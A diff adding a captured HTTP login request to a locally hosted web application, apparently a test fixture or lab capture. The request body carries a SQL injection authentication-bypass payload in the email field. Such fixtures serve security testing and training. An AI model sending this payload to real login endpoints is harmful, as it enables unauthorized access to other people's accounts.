@@ -1,0 +1,8 @@
+Captured from the UI login via browser CDP; original SHA-256: c7c4a4a72d8131b3379370a4c70d25df6f12bc1036419c4e680e38bf098d9978
+POST http://127.0.0.1:3000/rest/user/login HTTP/1.1
+Accept: application/json, text/plain, */*
+Content-Type: application/json
+Referer: http://127.0.0.1:3000/
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/155.0.0.0 Safari/537.36
+
+{"email": "' OR true--", "password": "x"}
